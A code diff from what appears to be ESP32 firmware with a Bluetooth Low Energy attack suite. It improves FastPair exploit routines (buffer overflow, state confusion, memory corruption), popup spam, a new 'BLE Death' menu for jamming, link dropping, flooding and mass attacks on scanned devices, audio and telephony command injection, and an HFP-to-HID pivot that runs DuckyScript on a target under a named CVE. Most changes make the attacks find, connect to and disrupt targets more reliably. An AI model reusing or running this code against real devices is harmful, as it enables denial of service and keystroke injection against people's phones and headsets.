@@ -3734,13 +3777,17 @@ bool FastPairExploitEngine::testBufferOverflow(NimBLEAddress target) {
     testPacket[0] = 0x00;
     testPacket[1] = 0x00;
 
+    bool readable = pChar->canRead();
     bool sent = pChar->writeValue(testPacket, sizeof(testPacket), true);
 
-    bool crashed = false;
-    try {
-        std::string response = pChar->readValue();
-        crashed = (response.length() == 0);
-    } catch (...) { crashed = true; }
+    // A crash can only be inferred when the characteristic was readable before
+    // the write and stops responding (or the link drops) afterwards.
+    bool crashed = !pClient->isConnected();
+    if (!crashed && readable) {
+        try {
+            pChar->readValue();
+        } catch (...) { crashed = true; }
+    }
 
     pClient->disconnect();
     BLEStateManager::unregisterClient(pClient);
@@ -3776,26 +3823,30 @@ bool FastPairExploitEngine::testStateConfusion(NimBLEAddress target) {
         return false;
     }
 
-    bool anyConfused = false;
+    bool anySent = false;
     uint8_t invalidPacket[10] = {0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
 
+    bool readable = pChar->canRead();
     for (int i = 0; i < 5; i++) {
         bool sent = pChar->writeValue(invalidPacket, sizeof(invalidPacket), true);
-        if (sent) anyConfused = true;
+        if (sent) anySent = true;
         delay(50);
     }
 
-    bool crashed = false;
-    try {
-        std::string response = pChar->readValue();
-        crashed = (response.length() == 0);
-    } catch (...) { crashed = true; }
+    // Same rule as the overflow test: only a lost link or a characteristic that
+    // used to answer and no longer does counts as a crash.
+    bool crashed = !pClient->isConnected();
+    if (!crashed && readable) {
+        try {
+            pChar->readValue();
+        } catch (...) { crashed = true; }
+    }
 
     pClient->disconnect();
     BLEStateManager::unregisterClient(pClient);
     NimBLEDevice::deleteClient(pClient);
     bleManager.cleanupAfterAttack();
-    return anyConfused && crashed;
+    return anySent && crashed;
 }
 
 void FastPairExploitEngine::logExploitResult(NimBLEAddress target, FastPairExploitType type, bool success) {
@@ -3885,15 +3936,11 @@ static String parseManufacturerData(const std::vector<uint8_t> &payload) {
         } else if (companyId == 0x0075) {
             if (payload[2] == 0x42 && payload[3] == 0x09) info += " Galaxy Buds";
             else if (payload[2] == 0x01 && payload[3] == 0x00) info += " Galaxy Watch";
-        } else if (companyId == 0xFE2C && payload.size() >= 7) {
-            uint32_t modelId = (payload[4] << 16) | (payload[5] << 8) | payload[6];
+        } else if (companyId == 0xFE2C && payload.size() >= 5) {
+            uint32_t modelId = ((uint32_t)payload[2] << 16) | ((uint32_t)payload[3] << 8) | payload[4];
             info += " Model: 0x" + String(modelId, HEX);
-            for (int i = 0; fastpair_models[i].name != nullptr; i++) {
-                if (fastpair_models[i].modelId == modelId) {
-                    info += " (" + String(fastpair_models[i].name) + ")";
-                    break;
-                }
-            }
+            String modelName = bleFastPairName(modelId);
+            if (modelName.length()) info += " (" + modelName + ")";
         }
     }
     return info;
@@ -3935,9 +3982,10 @@ void BLE_Sniffer() {
                     return;
                 }
                 pScan->setActiveScan(true);
-                pScan->setInterval(97);
-                pScan->setWindow(67);
+                pScan->setInterval(SCAN_INT);
+                pScan->setWindow(SCAN_WINDOW);
                 pScan->setDuplicateFilter(false);
+                pScan->setMaxResults(0xFF);
                 firstRun = false;
             }
             snifferPacketCount = 0;
@@ -3951,7 +3999,7 @@ void BLE_Sniffer() {
                 const NimBLEAdvertisedDevice *device = results.getDevice(i);
                 SnifferPacket packet;
                 packet.address = String(device->getAddress().toString().c_str());
-                packet.name = String(device->getName().c_str());
+                packet.name = bleAdvertisementLabel(device);
                 if (packet.name.isEmpty()) packet.name = "Unknown";
                 packet.rssi = device->getRSSI();
                 packet.timestamp = String(millis() / 1000);
@@ -4161,16 +4209,23 @@ void BLE_Sniffer() {
 // Target Selection Functions
 //=============================================================================
 
-String selectTargetFromScan(const char *title) {
+// Fills `scannerData` with a fresh scan and resolves GATT names for the
+// devices that advertise none. Selection UI lives in the callers, so a
+// multi-select or an attack can reuse the same scan instead of rescanning.
+static bool bleScanDevices(const char *title) {
     // Simple memory check - if heap is low, warn but continue
     if (heap_caps_get_free_size(MALLOC_CAP_DEFAULT) < 10000) {
         displayError("Low memory, scan may be unstable", true);
         // Don't return - let the user decide
     }
 
-    // DO NOT clear scannerData here - it persists between operations
+    // Each attack starts from a fresh scan. Keeping the previous list made the
+    // user pick devices that were no longer advertising, which then failed to
+    // connect.
+    scannerData.clear();
     g_selectedDevice.address = "";
     g_selectedDevice.name = "";
+    g_selectedDevice.addressType = BLE_ADDR_PUBLIC;
 
     bool bleWasActiveBefore = BLEConnected || (BLEDevice::getServer() != nullptr);
 #if !defined(LITE_VERSION)
@@ -4181,14 +4236,14 @@ String selectTargetFromScan(const char *title) {
     // FIX: Always call initBLE - it handles the case where stack was deinit'd
     if (!BLEStateManager::initBLE("Bruce-Scanner", ESP_PWR_LVL_P9)) {
         displayError("Failed to init BLE");
-        return "";
+        return false;
     }
 
     if (g_pBLEScan == nullptr) {
         g_pBLEScan = NimBLEDevice::getScan();
         if (!g_pBLEScan) {
             displayError("Failed to get scanner");
-            return "";
+            return false;
         }
         g_pBLEScan->setActiveScan(true);
         g_pBLEScan->setInterval(SCAN_INT);
@@ -4205,68 +4260,58 @@ String selectTargetFromScan(const char *title) {
     tft.setTextColor(bruceConfig.priColor, bruceConfig.bgColor);
     tft.drawString("Scanning for devices...", sg.listL, sg.top, 1);
 
-    int activeScanTime = ACTIVE_SCAN_TIME;
-    int passiveScanTime = PASSIVE_SCAN_TIME;
+    int scanTime = ACTIVE_SCAN_TIME;
+    if (heap_caps_get_free_size(MALLOC_CAP_DEFAULT) < 15000) scanTime = 5;
+    if (scanTime < 4) scanTime = 4;
 
-    if (heap_caps_get_free_size(MALLOC_CAP_DEFAULT) < 15000) {
-        activeScanTime = 3;
-        passiveScanTime = 3;
-    }
-
-    // === ACTIVE SCAN ===
+    // One continuous active scan for the whole window. The old code ran an
+    // active scan and then a passive one, but getResults(duration, false) clears
+    // the result vector on every call, so the second scan threw away everything
+    // the first one found. This is why the list looked short and why a device
+    // could show a name on one attempt and a bare MAC on the next.
     g_pBLEScan->setActiveScan(true);
+    g_pBLEScan->setDuplicateFilter(false);
+    g_pBLEScan->setMaxResults(0xFF);
+
     tft.setTextColor(bleDim(), bruceConfig.bgColor);
-    tft.drawString("Active scan (" + String(activeScanTime) + "s)...", sg.listL, sg.top + sg.rowH, 1);
+    int statusY = sg.top + sg.rowH;
 
     try {
-        BLEScanResults activeResults = g_pBLEScan->getResults(activeScanTime * 1000, false);
-        for (int i = 0; i < activeResults.getCount(); i++) {
-            const NimBLEAdvertisedDevice *device = activeResults.getDevice(i);
-            if (!device) continue;
-
-            String address = String(device->getAddress().toString().c_str());
-            String name = String(device->getName().c_str());
-            if (name.isEmpty() || name == "(null)" || name == "null" || name == "NULL") {
-                // name = "Unknown";
-                name = address;
-            }
-            int rssi = device->getRSSI();
-            if (rssi == 0) rssi = -100;
-
-            bool fastPair = false, hasHFP = false;
-            uint8_t deviceType = 0;
-
-            if (device->haveServiceUUID()) {
-                NimBLEUUID uuid = device->getServiceUUID();
-                std::string uuidStr = uuid.toString();
-                if (uuidStr.find("fe2c") != std::string::npos) fastPair = true;
-                if (uuidStr.find("111e") != std::string::npos || uuidStr.find("111f") != std::string::npos)
-                    hasHFP = true;
-                if (uuidStr.find("110e") != std::string::npos || uuidStr.find("110f") != std::string::npos)
-                    deviceType |= 0x01;
-                if (uuidStr.find("1812") != std::string::npos) deviceType |= 0x02;
-            }
-
-            scannerData.addDevice(name, address, rssi, fastPair, hasHFP, deviceType);
+        if (!g_pBLEScan->start(scanTime * 1000, false)) {
+            displayError("BLE scan failed to start");
+            return false;
         }
 
-        // === PASSIVE SCAN ===
-        g_pBLEScan->setActiveScan(false);
-        tft.setTextColor(bleDim(), bruceConfig.bgColor);
-        tft.drawString(
-            "Passive scan (" + String(passiveScanTime) + "s)...", sg.listL, sg.top + 2 * sg.rowH, 1
-        );
+        uint32_t started = millis();
+        uint32_t lastPaint = 0;
+        while (g_pBLEScan->isScanning()) {
+            uint32_t elapsed = millis() - started;
+            if (millis() - lastPaint > 200) {
+                lastPaint = millis();
+                int left = (elapsed / 1000 < (uint32_t)scanTime)
+                               ? scanTime - (int)(elapsed / 1000)
+                               : 0;
+                // Live counter: the number of devices keeps climbing while the
+                // window counts down, so a short list is visibly a range problem
+                // instead of looking like a finished scan.
+                String line = String("Scanning ") + left + "s left - " +
+                              String((int)g_pBLEScan->getResults().getCount()) + " found";
+                tft.fillRect(sg.listL, statusY, sg.listW, 8 * FP + 2, bruceConfig.bgColor);
+                tft.setTextColor(bleDim(), bruceConfig.bgColor);
+                tft.drawString(bleFit(line, sg.listW), sg.listL, statusY, 1);
+            }
+            if (check(EscPress)) { g_pBLEScan->stop(); break; }
+            vTaskDelay(pdMS_TO_TICKS(50));
+        }
 
-        BLEScanResults passiveResults = g_pBLEScan->getResults(passiveScanTime * 1000, false);
-
-        for (int i = 0; i < passiveResults.getCount(); i++) {
-            const NimBLEAdvertisedDevice *device = passiveResults.getDevice(i);
+        BLEScanResults results = g_pBLEScan->getResults();
+        for (int i = 0; i < results.getCount(); i++) {
+            const NimBLEAdvertisedDevice *device = results.getDevice(i);
             if (!device) continue;
 
             String address = String(device->getAddress().toString().c_str());
-            String name = String(device->getName().c_str());
+            String name = bleAdvertisementLabel(device);
             if (name.isEmpty() || name == "(null)" || name == "null" || name == "NULL") {
-                // name = "Unknown";
                 name = address;
             }
             int rssi = device->getRSSI();
@@ -4275,9 +4320,11 @@ String selectTargetFromScan(const char *title) {
             bool fastPair = false, hasHFP = false;
             uint8_t deviceType = 0;
 
-            if (device->haveServiceUUID()) {
-                NimBLEUUID uuid = device->getServiceUUID();
-                std::string uuidStr = uuid.toString();
+            // Iterate every advertised UUID: the old single-UUID check missed
+            // FastPair/HFP tags whenever another service appeared first.
+            int svcCount = device->getServiceUUIDCount();
+            for (int s = 0; s < svcCount; s++) {
+                std::string uuidStr = device->getServiceUUID(s).toString();
                 if (uuidStr.find("fe2c") != std::string::npos) fastPair = true;
                 if (uuidStr.find("111e") != std::string::npos || uuidStr.find("111f") != std::string::npos)
                     hasHFP = true;
@@ -4286,24 +4333,63 @@ String selectTargetFromScan(const char *title) {
                 if (uuidStr.find("1812") != std::string::npos) deviceType |= 0x02;
             }
 
-            scannerData.addDevice(name, address, rssi, fastPair, hasHFP, deviceType);
+            scannerData.addDevice(
+                name, address, rssi, fastPair, hasHFP, deviceType, device->getAddressType()
+            );
         }
     } catch (...) {
         displayError("BLE scan error");
         if (g_pBLEScan) { g_pBLEScan->clearResults(); }
-        return "";
+        return false;
     }
 
     if (g_pBLEScan) {
-        g_pBLEScan->stop();
+        if (g_pBLEScan->isScanning()) g_pBLEScan->stop();
         g_bleScanActive = false;
+    }
+
+    // Devices that advertise no name are the common case. Read the standard
+    // GATT Device Name / Model Number from a few of them so the list shows the
+    // real product instead of a bare MAC. Bounded so the scan stays usable.
+    const int MAX_NAME_LOOKUPS = 8;
+    int lookedUp = 0;
+    if (heap_caps_get_free_size(MALLOC_CAP_DEFAULT) > 20000) {
+        for (size_t i = 0; i < scannerData.deviceAddresses.size() && lookedUp < MAX_NAME_LOOKUPS; i++) {
+            if (scannerData.deviceNames[i] != scannerData.deviceAddresses[i]) continue;
+            if (check(EscPress)) break;
+
+            String gattName, model, vendor;
+            NimBLEAddress addr(
+                std::string(scannerData.deviceAddresses[i].c_str()), scannerData.deviceAddressTypes[i]
+            );
+            showAttackProgress(
+                String("Reading name " + String(lookedUp + 1) + "/" + String(MAX_NAME_LOOKUPS) + "...")
+                    .c_str(),
+                TFT_WHITE
+            );
+            if (bleResolveGattIdentity(addr, gattName, model, vendor)) {
+                String label = gattName;
+                if (!label.length()) label = model;
+                if (!label.length() && vendor.length()) label = vendor + " device";
+                if (label.length()) scannerData.setDeviceName(i, label);
+            }
+            lookedUp++;
+        }
     }
 
     DeviceSnapshot *snapshot = scannerData.getSnapshot();
     if (!snapshot || snapshot->count == 0) {
         displayWarning("No BLE devices in range", true);
-        return "";
+        return false;
     }
+    return true;
+}
+
+String selectTargetFromScan(const char *title) {
+    if (!bleScanDevices(title)) return "";
+
+    DeviceSnapshot *snapshot = scannerData.getSnapshot();
+    if (!snapshot || snapshot->count == 0) return "";
 
     // size_t deviceCount = snapshot->count;
     size_t deviceCount = scannerData.deviceAddresses.size();
@@ -4329,6 +4415,7 @@ String selectTargetFromScan(const char *title) {
                 snapshot->hfp[j] = tempHfp;
 
                 std::swap(snapshot->types[i], snapshot->types[j]);
+                std::swap(snapshot->addressTypes[i], snapshot->addressTypes[j]);
             }
         }
     }
@@ -4402,6 +4489,7 @@ String selectTargetFromScan(const char *title) {
             g_selectedDevice.hasFastPair = snapshot->fastPair[selectedIdx];
             g_selectedDevice.hasHFP = snapshot->hfp[selectedIdx];
             g_selectedDevice.deviceType = snapshot->types[selectedIdx];
+            g_selectedDevice.addressType = snapshot->addressTypes[selectedIdx];
 
             String returnMac = selectedMAC;
             returnMac.trim();
@@ -4416,6 +4504,11 @@ String selectTargetFromScan(const char *title) {
 
 String selectMultipleTargetsFromScan(const char *title, std::vector<NimBLEAddress> &targets) {
     targets.clear();
+
+    // Multi-select used to assume a scan had already run, so calling it first
+    // (BLE Death > Mass) always reported "No devices found". Scan when empty.
+    if (scannerData.size() == 0 && !bleScanDevices(title)) return "";
+    scannerData.getSnapshot(); // keeps the cache warm for the row renderer
 
     DeviceSnapshot *snapshot = scannerData.getSnapshot();
     if (!snapshot || snapshot->count == 0) {
@@ -4477,7 +4570,7 @@ String selectMultipleTargetsFromScan(const char *title, std::vector<NimBLEAddres
         picked[chosen] = !picked[chosen];
         if (picked[chosen]) {
             targets.push_back(
-                NimBLEAddress(std::string(snapshot->addresses[chosen].c_str()), BLE_ADDR_PUBLIC)
+                NimBLEAddress(std::string(snapshot->addresses[chosen].c_str()), snapshot->addressTypes[chosen])
             );
         } else {
             for (auto it = targets.begin(); it != targets.end(); ++it) {
@@ -4497,7 +4590,7 @@ String selectMultipleTargetsFromScan(const char *title, std::vector<NimBLEAddres
 // parseAddress - Fixed MAC extraction
 //=============================================================================
 
-NimBLEAddress parseAddress(const String &addressInfo) {
+NimBLEAddress parseAddress(const String &addressInfo, uint8_t addressType) {
     String cleanAddr = addressInfo;
     cleanAddr.trim();
     cleanAddr.toUpperCase();
@@ -4527,7 +4620,7 @@ NimBLEAddress parseAddress(const String &addressInfo) {
                         }
                     }
                 }
-                if (valid) { return NimBLEAddress(std::string(possibleMac.c_str()), BLE_ADDR_PUBLIC); }
+                if (valid) { return NimBLEAddress(std::string(possibleMac.c_str()), addressType); }
             }
         } else if (c == ':') {
             colonCount++;
@@ -4558,12 +4651,12 @@ NimBLEAddress parseAddress(const String &addressInfo) {
         }
         if (valid) {
             substr.toUpperCase();
-            return NimBLEAddress(std::string(substr.c_str()), BLE_ADDR_PUBLIC);
+            return NimBLEAddress(std::string(substr.c_str()), addressType);
         }
     }
 
     Serial.println("[WARN] Invalid MAC address format: " + addressInfo);
-    return NimBLEAddress(std::string(""), BLE_ADDR_PUBLIC);
+    return NimBLEAddress(std::string(""), addressType);
 }
 
 //=============================================================================
@@ -4811,14 +4904,62 @@ void showWelcomeScreen() {
 // BleSuiteMenu - FIXED: Init ONCE at entry
 //=============================================================================
 
+//=============================================================================
+// BLE Death Attack menu
+//=============================================================================
+
+void showBleDeathMenu() {
+    const int ITEMS = 5;
+    const char *items[] = {
+        "Sweep (block discovery)",
+        "Link Drop (one target)",
+        "Flood (one target)",
+        "Mass (all scanned)",
+        "Back"
+    };
+
+    // Duration is part of the attack: a 3 s sweep does nothing visible, a 60 s
+    // flood is a battery drain. Let the operator pick instead of hardcoding.
+    const int DURATIONS = 4;
+    const char *durationLabels[] = {"10 seconds", "20 seconds", "30 seconds", "60 seconds"};
+    const unsigned long durationValues[] = {10000UL, 20000UL, 30000UL, 60000UL};
+
+    int selected = 0;
+    while (true) {
+        int choice = bleListLoop("BLE Death Attack", ITEMS, "SEL run  ESC back", bleTextRow(items), &selected);
+        if (choice < 0 || choice == ITEMS - 1) return;
+
+        bool jammer = bleDeathHasJammer();
+        if (choice == 0 && !jammer) {
+            showAttackResult(false, "NRF24 module not detected");
+            continue;
+        }
+
+        const char *warning = choice == 0   ? "Sweep 2.4GHz advertising channels?"
+                              : choice == 1 ? "Drop links to a selected device?"
+                              : choice == 2 ? "Flood a selected device?"
+                                            : "Mass attack every scanned device?";
+        if (!confirmAttack(warning)) continue;
+
+        int durIdx = bleListLoop(
+            "Duration", DURATIONS, "SEL start  ESC back", bleTextRow(durationLabels)
+        );
+        if (durIdx < 0) continue;
+
+        bleDeathRunInteractive((BleDeathMode)choice, durationValues[durIdx]);
+    }
+}
+
+//=============================================================================
+
 void BleSuiteMenu() {
-    // FIX: Init BLE stack ONCE when entering the suite
     BLEStateManager::initBLE("Bruce-BLESuite", ESP_PWR_LVL_P9);
 
     // Clear data when entering the menu
     scannerData.clear();
     g_selectedDevice.address = "";
     g_selectedDevice.name = "";
+    g_selectedDevice.addressType = BLE_ADDR_PUBLIC;
 
     showWelcomeScreen();
 
@@ -4854,6 +4995,7 @@ void BleSuiteMenu() {
             scannerData.clear();
             g_selectedDevice.address = "";
             g_selectedDevice.name = "";
+            g_selectedDevice.addressType = BLE_ADDR_PUBLIC;
 
             // Deinit BLE stack when exiting the suite
             BLEStateManager::deinitBLE(true);
@@ -4893,7 +5035,10 @@ void executeAttackWithTargetScan(int attackIndex) {
     String targetInfo = selectTargetFromScan(getScanTitle(attackIndex));
     if (targetInfo.isEmpty()) return;
 
-    NimBLEAddress target = parseAddress(targetInfo);
+    // Preserve the address type captured during the scan. Forcing PUBLIC here
+    // made every random/resolvable-address device fail to connect.
+    NimBLEAddress target = NimBLEAddress(std::string(targetInfo.c_str()), g_selectedDevice.addressType);
+    if (target.isNull()) target = parseAddress(targetInfo, g_selectedDevice.addressType);
     if (!confirmAttack(target.toString().c_str())) return;
 
     SelectedDevice deviceInfo = g_selectedDevice;
@@ -4911,9 +5056,6 @@ void executeAttackWithTargetScan(int attackIndex) {
         case 9: showTestingSubMenu(target, deviceInfo); break;
         case 10: runUniversalAttack(target, deviceInfo); break;
     }
-
-    showAttackProgress("Attack complete. Press any key to continue...", TFT_GREEN);
-    while (!check(EscPress) && !check(SelPress) && !check(PrevPress) && !check(NextPress)) delay(50);
 
     if (g_pBLEScan) {
         g_pBLEScan->stop();
@@ -4960,69 +5102,84 @@ void showFastPairSubMenu(NimBLEAddress target, SelectedDevice deviceInfo) {
     FastPairExploitEngine fpEngine;
 
     if (choice == 8) {
-        fpEngine.smartExploit(target);
+        if (!fpEngine.smartExploit(target)) showAttackResult(false, "FastPair payload failed");
         return;
     }
 
-    NimBLEClient *pClient = nullptr;
+    if (choice == 6) {
+        const char *popupOptions[] = {"Regular", "Fun", "Prank", "Custom"};
+        int popupChoice = showSubMenu("Popup Type", popupOptions, 4);
+        if (popupChoice == -1) return;
+        fpEngine.spamFastPairPopups((FastPairPopupType)popupChoice, 100);
+        showAttackResult(true, "Popup spam finished");
+        return;
+    }
+
+    if (choice == 0) {
+        fpEngine.testVulnerability(target);
+        return;
+    }
+
+    // Rapid connection tears the stack down and reconnects internally. It must
+    // run on its own; holding a client across that call would leave a dangling
+    // pointer.
+    if (choice == 5) {
+        bool ok = fpEngine.executeRapidConnection(target, nullptr);
+        showAttackResult(ok, ok ? "Rapid connections completed" : "No connection established");
+        return;
+    }
+
+    String connectionMethod = "";
+    NimBLEClient *pClient = attemptConnectionWithStrategies(target, connectionMethod);
+    if (!pClient) {
+        showAttackResult(false, "Connect failed");
+        return;
+    }
+
+    NimBLERemoteService *pService = pClient->getService(NimBLEUUID((uint16_t)0xFE2C));
     NimBLERemoteCharacteristic *pKbpChar = nullptr;
-
-    if (choice <= 5 || choice == 7) {
-        String connectionMethod = "";
-        pClient = attemptConnectionWithStrategies(target, connectionMethod);
-        if (pClient) {
-            BLEStateManager::registerClient(pClient);
-            NimBLERemoteService *pService = pClient->getService(NimBLEUUID((uint16_t)0xFE2C));
-            if (pService) {
-                WhisperPairExploit whisper;
-                pKbpChar = whisper.findKBPCharacteristic(pService);
-            }
-        }
+    if (pService) {
+        WhisperPairExploit whisper;
+        pKbpChar = whisper.findKBPCharacteristic(pService);
     }
-
-    switch (choice) {
-        case 0: fpEngine.testVulnerability(target); break;
-        case 1:
-            if (pKbpChar) fpEngine.executeMemoryCorruption(pKbpChar);
-            break;
-        case 2:
-            if (pKbpChar) fpEngine.executeStateConfusion(pKbpChar);
-            break;
-        case 3:
-            if (pKbpChar) fpEngine.executeCryptoOverflow(pKbpChar);
-            break;
-        case 4:
-            if (pKbpChar) fpEngine.executeHandshakeFault(pKbpChar);
-            break;
-        case 5:
-            if (pKbpChar) fpEngine.executeRapidConnection(target, pKbpChar);
-            break;
-        case 6: {
-            const char *popupOptions[] = {"Regular", "Fun", "Prank", "Custom"};
-            int popupChoice = showSubMenu("Popup Type", popupOptions, 4);
-            if (popupChoice != -1) { fpEngine.spamFastPairPopups((FastPairPopupType)popupChoice, 100); }
-            break;
-        }
-        case 7:
-            if (pKbpChar) {
-                fpEngine.executeMemoryCorruption(pKbpChar);
-                delay(200);
-                fpEngine.executeStateConfusion(pKbpChar);
-                delay(200);
-                fpEngine.executeCryptoOverflow(pKbpChar);
-                delay(200);
-                fpEngine.executeHandshakeFault(pKbpChar);
-                delay(200);
-                fpEngine.executeRapidConnection(target, pKbpChar);
-            }
-            break;
-    }
-
-    if (pClient) {
+    if (!pKbpChar) {
         pClient->disconnect();
         BLEStateManager::unregisterClient(pClient);
         NimBLEDevice::deleteClient(pClient);
+        showAttackResult(false, "No writable FastPair characteristic");
+        return;
     }
+
+    bool delivered = false;
+    switch (choice) {
+        case 1: delivered = fpEngine.executeMemoryCorruption(pKbpChar); break;
+        case 2: delivered = fpEngine.executeStateConfusion(pKbpChar); break;
+        case 3: delivered = fpEngine.executeCryptoOverflow(pKbpChar); break;
+        case 4: delivered = fpEngine.executeHandshakeFault(pKbpChar); break;
+        case 7:
+            delivered = fpEngine.executeMemoryCorruption(pKbpChar);
+            delay(200);
+            delivered |= fpEngine.executeStateConfusion(pKbpChar);
+            delay(200);
+            delivered |= fpEngine.executeCryptoOverflow(pKbpChar);
+            delay(200);
+            delivered |= fpEngine.executeHandshakeFault(pKbpChar);
+            break;
+    }
+
+    bool stillConnected = pClient->isConnected();
+    pClient->disconnect();
+    BLEStateManager::unregisterClient(pClient);
+    NimBLEDevice::deleteClient(pClient);
+
+    if (choice == 7) {
+        bool rapid = fpEngine.executeRapidConnection(target, nullptr);
+        delivered |= rapid;
+    }
+
+    if (!delivered) showAttackResult(false, "Payload rejected by target");
+    else if (!stillConnected) showAttackResult(true, "Payload delivered; target disconnected");
+    else showAttackResult(false, "Payload delivered; target survived");
 }
 
 void showHFPSubMenu(NimBLEAddress target, SelectedDevice deviceInfo) {
@@ -5622,41 +5779,45 @@ void executeAudioTest(int testIndex, NimBLEAddress target) {
 
     AudioAttackService audioAttack;
     switch (testIndex) {
-        case 0:
+        case 0: {
             showAttackProgress("Testing AVRCP service...", TFT_WHITE);
             if (pClient->discoverAttributes()) {
                 NimBLERemoteService *pService = pClient->getService(NimBLEUUID((uint16_t)0x110E));
                 if (pService) {
-                    audioAttack.attackAVRCP(pService);
-                    showAttackResult(true, "AVRCP test completed");
+                    bool ok = audioAttack.attackAVRCP(pService);
+                    showAttackResult(ok, ok ? "AVRCP command accepted" : "AVRCP command rejected");
                 } else showAttackResult(false, "No AVRCP service found");
             }
             break;
-        case 1:
+        }
+        case 1: {
             showAttackProgress("Testing Media Control...", TFT_WHITE);
             if (pClient->discoverAttributes()) {
                 NimBLERemoteService *pService = pClient->getService(NimBLEUUID((uint16_t)0x1843));
                 if (pService) {
-                    audioAttack.attackAudioMedia(pService);
-                    showAttackResult(true, "Media control test completed");
+                    bool ok = audioAttack.attackAudioMedia(pService);
+                    showAttackResult(ok, ok ? "Media command accepted" : "Media command rejected");
                 } else showAttackResult(false, "No Media service found");
             }
             break;
-        case 2:
+        }
+        case 2: {
             showAttackProgress("Testing Telephony...", TFT_WHITE);
             if (pClient->discoverAttributes()) {
                 NimBLERemoteService *pService = pClient->getService(NimBLEUUID((uint16_t)0x1124));
                 if (pService) {
-                    audioAttack.attackTelephony(pService);
-                    showAttackResult(true, "Telephony test completed");
+                    bool ok = audioAttack.attackTelephony(pService);
+                    showAttackResult(ok, ok ? "Telephony command accepted" : "Telephony command rejected");
                 } else showAttackResult(false, "No Telephony service found");
             }
             break;
-        case 3:
+        }
+        case 3: {
             showAttackProgress("Testing all audio services...", TFT_WHITE);
-            audioAttack.executeAudioAttack(target);
-            showAttackResult(true, "Complete audio test done");
+            bool ok = audioAttack.executeAudioAttack(target);
+            showAttackResult(ok, ok ? "Audio services accepted a command" : "No audio command accepted");
             break;
+        }
     }
     pClient->disconnect();
     BLEStateManager::unregisterClient(pClient);
@@ -5673,7 +5834,7 @@ void runHFPHIDPivotAttack(NimBLEAddress target) {
     showAttackProgress("Testing HFP vulnerability...", TFT_WHITE);
 
     if (hfp.testCVE202536911(target)) {
-        showAttackProgress("Device vulnerable! Attempting HFP connection...", TFT_GREEN);
+        showAttackProgress("HFP service exposed. Connecting...", TFT_GREEN);
 
         if (hfp.establishHFPConnection(target)) {
             showAttackProgress("HFP connected! Pivoting to HID...", TFT_CYAN);
@@ -5690,7 +5851,7 @@ void runHFPHIDPivotAttack(NimBLEAddress target) {
                 cleanup.disable();
 
                 if (scriptSuccess) showAttackResult(true, "HFP → HID → DuckyScript chain successful!");
-                else showAttackResult(true, "HFP → HID pivot worked but script failed");
+                else showAttackResult(false, "HID pivot worked but script was rejected");
             } else {
                 cleanup.disable();
                 showAttackResult(false, "HFP worked but HID pivot failed");
@@ -5701,7 +5862,7 @@ void runHFPHIDPivotAttack(NimBLEAddress target) {
         }
     } else {
         cleanup.disable();
-        showAttackResult(false, "Device not vulnerable to CVE-2025-36911");
+        showAttackResult(false, "No HFP service (CVE-2025-36911 N/A)");
     }
 }
 
